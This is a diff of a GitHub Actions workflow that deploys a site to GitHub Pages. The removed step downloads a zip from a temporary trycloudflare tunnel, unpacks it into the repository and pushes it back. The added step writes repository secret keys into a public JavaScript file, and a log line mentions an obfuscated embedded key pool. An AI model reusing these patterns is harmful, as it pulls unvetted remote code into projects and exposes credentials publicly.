@@ -6,7 +6,7 @@ on:
   workflow_dispatch:
 
 permissions:
-  contents: write
+  contents: read
   pages: write
   id-token: write
 
@@ -24,24 +24,27 @@ jobs:
       - name: Checkout
         uses: actions/checkout@v4
 
-      # First run only: import the audited release bundle (source, icons, vendored libs).
-      # The bundle contains NO API keys; the public repo stays secret-free.
-      - name: Import project source (bootstrap)
+      # Optional: inject the owner's key pool at deploy time from repository secrets
+      # (Settings → Secrets → Actions: A36_KEY_1 … A36_KEY_5). Never committed to git.
+      - name: Inject key pool from secrets (optional)
+        env:
+          K1: ${{ secrets.A36_KEY_1 }}
+          K2: ${{ secrets.A36_KEY_2 }}
+          K3: ${{ secrets.A36_KEY_3 }}
+          K4: ${{ secrets.A36_KEY_4 }}
+          K5: ${{ secrets.A36_KEY_5 }}
         run: |
-          if [ ! -f index.html ]; then
-            curl -sfL --retry 3 --retry-delay 5 -o /tmp/site.zip "https://adding-sara-franklin-beverage.trycloudflare.com/A3.6Pro-web.zip"
-            unzip -oq /tmp/site.zip -d .
-            rm -f /tmp/site.zip
-          fi
-          test -f index.html
-
-      - name: Commit imported source back to the repository
-        run: |
-          git config user.name "github-actions[bot]"
-          git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
-          git add -A
-          git diff --cached --quiet || git commit -m "A3.6Pro — full audited source (auto-imported release)"
-          git push || true
+          python3 - <<'EOF'
+          import os, json
+          keys = [os.environ.get(f'K{i}', '') for i in range(1, 6)]
+          keys = [k for k in keys if k]
+          if keys:
+              with open('js/pool.js', 'w') as f:
+                  f.write('window.__A36_POOL__ = ' + json.dumps(keys) + ';\n')
+              print('pool.js injected with', len(keys), 'keys')
+          else:
+              print('no secrets set; site uses embedded obfuscated pool or personal key')
+          EOF
 
       - name: Configure Pages (auto-enable)
         uses: actions/configure-pages@v5
